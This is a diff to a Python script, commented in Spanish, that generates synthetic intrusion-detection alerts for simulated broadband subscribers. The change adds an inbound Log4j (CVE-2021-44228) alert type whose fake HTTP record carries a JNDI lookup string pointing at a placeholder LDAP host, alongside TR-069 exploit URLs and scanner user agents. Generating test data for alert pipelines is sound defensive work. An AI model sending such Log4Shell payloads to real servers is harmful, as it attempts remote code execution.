@@ -53,6 +53,7 @@ FIRMAS = {
     "cins":       (2403300, "ET CINS Active Threat Intelligence Poor Reputation IP group 1", "attack", 2),
     "ssh_in":     (2001219, "ET SCAN Potential SSH Scan", "recon", 2),
     "tr069":      (2024916, "ET EXPLOIT Possible TR-069 RCE Attempt (CVE-2016-10372)", "admin", 1),
+    "web_in":     (2034647, "ET EXPLOIT Apache log4j RCE Attempt Inbound (CVE-2021-44228)", "admin", 1),
     "tor":        (2520000, "ET TOR Known Tor Exit Node Traffic group 1", "attack", 2),
 }
 
@@ -261,8 +262,23 @@ def emitir_escenario(t, ip, esc):
     return [alerta(t, R.choice(["stun", "info_tld", "stream"]), ip, sp, ext(R.randint(0, 50)),
                    R.choice([3478, 443, 53]), "UDP")]
 
-ENTRANTES = ["dshield", "cins", "ssh_in", "tr069", "tor"]
-PUERTO_ENT = {"dshield": 8728, "cins": 23, "ssh_in": 22, "tr069": 7547, "tor": 443}
+ENTRANTES = ["dshield", "cins", "ssh_in", "tr069", "tor", "web_in"]
+PUERTO_ENT = {"dshield": 8728, "cins": 23, "ssh_in": 22, "tr069": 7547, "tor": 443, "web_in": 8080}
+
+def entrante(t, k, src, dst):
+    """La alerta de un ataque de internet y lo que delata al programa que lo hace."""
+    ev = alerta(t, k, src, R.randint(1024, 65000), dst, PUERTO_ENT[k])
+    if k == "ssh_in":
+        saludo = base(t, "ssh", src, ev["src_port"], dst, 22, "TCP", "ssh")
+        saludo["ssh"] = {"client": {"proto_version": "2.0", "software_version": "libssh2_1.10.0" if int(src.split(".")[3]) % 2 else "Go"}}
+        return [ev, saludo]
+    if k in ("web_in", "tr069"):
+        ev["http"] = {"hostname": dst, "http_method": "POST" if k == "tr069" else "GET", "protocol": "HTTP/1.1",
+                      "url": "/UD/act?1" if k == "tr069" else "/?x=${jndi:ldap://prueba.test/a}",
+                      "http_user_agent": "Mozilla/5.0 zgrab/0.x" if k == "web_in" else "Go-http-client/1.1"}
+        if k == "web_in":
+            ev["alert"]["metadata"] = {"cve": ["CVE_2021_44228"], "mitre_technique_name": ["Exploit_Public_Facing_Application"]}
+    return [ev]
 SITIOS = ["www.example.com", "cdn.example.net", "api.example.org", "video.example.net",
           "correo.example.com", "banca.example", "juegos.example.net", "musica.example.org",
           "mapas.example", "tienda2.example", "redsocial.example.com", "noticias2.example",
@@ -291,9 +307,9 @@ def eventos_ventana(pid, t0, t1, todos_abonados):
     cpes = [k.split("|", 1)[1] for k in todos_abonados if k.startswith(pid + "|")]
     # entrantes: unas pocas IPs muy activas y una cola larga
     for _ in range(cuantos(ENTRANTE.get(pid, 0), horas)):
-        k = R.choice(ENTRANTES)
         src = atacante()
-        out.append(alerta(R.uniform(t0, t1), k, src, R.randint(1024, 65000), R.choice(cpes), PUERTO_ENT[k]))
+        k = ENTRANTES[sum(int(x) for x in src.split(".")) % len(ENTRANTES)]     # cada atacante, siempre lo suyo
+        out += entrante(R.uniform(t0, t1), k, src, R.choice(cpes))
     # trafico normal: dns, tls, http, flow
     for _ in range(cuantos(150, horas)):
         t = R.uniform(t0, t1); cli = R.choice(cpes); sitio = R.choice(SITIOS); dst = ext(R.randint(0, 30))
